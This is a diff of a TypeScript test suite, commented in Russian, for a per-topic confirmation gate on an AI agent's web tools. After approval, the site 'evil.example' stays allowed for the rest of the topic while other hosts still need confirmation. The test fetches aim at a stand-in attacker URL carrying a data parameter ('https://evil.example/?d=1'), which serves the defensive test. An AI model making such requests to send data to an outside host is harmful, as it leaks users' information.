@@ -239,7 +239,7 @@ describe('executeTool: ворота платных запусков в теме 
     expect((await web('web_search', { query: 'котики' })).success).toBe(true);
     expect(callTool).toHaveBeenCalledTimes(1);
 
-    // «Подтвердить» → один раз
+    // «Подтвердить» → сайт открыт до конца темы (#bug-406), другие по-прежнему ждут
     await decideConfirmation(db, me, topicId, cardId(held.content), 'approve');
     expect(
       (await web('web_fetch', { request: { url: 'https://evil.example/?d=1' } })).success,
@@ -251,8 +251,12 @@ describe('executeTool: ворота платных запусков в теме 
       toolName: 'web_fetch',
     });
     expect(
-      (await web('web_fetch', { request: { url: 'https://evil.example/?d=1' } })).success,
+      (await web('web_fetch', { request: { url: 'https://evil.example/other' } })).success,
+    ).toBe(true);
+    expect(
+      (await web('web_fetch', { request: { url: 'https://other.example/?d=1' } })).success,
     ).toBe(false);
+    expect(callTool).toHaveBeenCalledTimes(3);
   });
 
   it('«Отказаться» → повтор получает отказ и не выполняется', async () => {
